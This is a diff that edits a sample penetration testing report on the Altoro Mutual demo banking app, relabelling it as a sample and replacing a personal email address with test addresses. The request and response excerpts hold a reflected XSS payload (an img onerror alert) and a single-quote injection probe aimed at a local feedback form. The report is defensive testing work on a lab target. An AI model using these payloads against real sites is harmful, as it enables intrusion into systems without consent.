@@ -1,4 +1,4 @@
-# Web Application Penetration Testing Report
+# Sample Web Application Penetration Testing Report
 
 ## Altoro Mutual
 
@@ -412,7 +412,7 @@ Each ID links to its detailed finding in Section 8. TBD indicates a pending asse
 
 ## 8. Detailed Vulnerability Findings
 
-Each heading uses the identifier from Section 7. Candidate and DOC entries are excluded from the confirmed totals.
+Each heading uses the identifier from Section 7. 
 
 <ol type="1">
 
@@ -1266,7 +1266,7 @@ POST /altoromutual/sendFeedback HTTP/1.1
 Host: 127.0.0.1:8082
 Content-Type: application/x-www-form-urlencoded
 
-cfile=comments.txt&name=<img+src=1+onerror=alert(1)>&email_addr=gbshanshan@gmail.com&subject=test+subject&comments=test+question&submit=+Submit+
+cfile=comments.txt&name=<img+src=1+onerror=alert(1)>&email_addr=testuser1@gmail.com&subject=test+subject&comments=test+question&submit=+Submit+
 ```
 
 <b>Response</b>
@@ -1274,7 +1274,7 @@ cfile=comments.txt&name=<img+src=1+onerror=alert(1)>&email_addr=gbshanshan@gmail
 	 
 		 <p>Thank you for your comments, <img src=1 onerror=alert(1)>.  They will be reviewed by our Customer Service staff and given the full attention that they deserve. 
 		  
-			 Our reply will be sent to your email: gbshanshan@gmail.com
+			 Our reply will be sent to your email: testuser1@gmail.com
 		
 		</p>
 ```
@@ -1536,7 +1536,7 @@ Host: 127.0.0.1:8082
 Content-Type: application/x-www-form-urlencoded
 Content-Length: 149
 
-cfile=comments.txt&name=<img+src%3d1+onerror%3dalert(1)>&email_addr=gbshanshan%40gmail.com&subject=test+subject&comments=test+comment&submit=+Submit+
+cfile=comments.txt&name=<img+src%3d1+onerror%3dalert(1)>&email_addr=testuser2%40gmail.com&subject=test+subject&comments=test+comment&submit=+Submit+
 ```
 
 
@@ -1734,7 +1734,7 @@ Host: 127.0.0.1:8082
 Content-Type: application/x-www-form-urlencoded
 Content-Length: 124
 
-cfile=comments.txt&name=test'&email_addr=gbshanshan@gmail.com&subject=test+subject+2&comments=test+comment+2&submit=+Submit+
+cfile=comments.txt&name=test'&email_addr=testuser3@gmail.com&subject=test+subject+2&comments=test+comment+2&submit=+Submit+
 ```
 
 **HTTP Response**
@@ -1750,7 +1750,7 @@ HTTP/1.1 200
 		 
 		 <p>Thank you for your comments, test'.  They will be reviewed by our Customer Service staff and given the full attention that they deserve. 
 		  
-			 Our reply will be sent to your email: gbshanshan@gmail.com
+			 Our reply will be sent to your email: testuser3@gmail.com
 		
 		</p>
 		
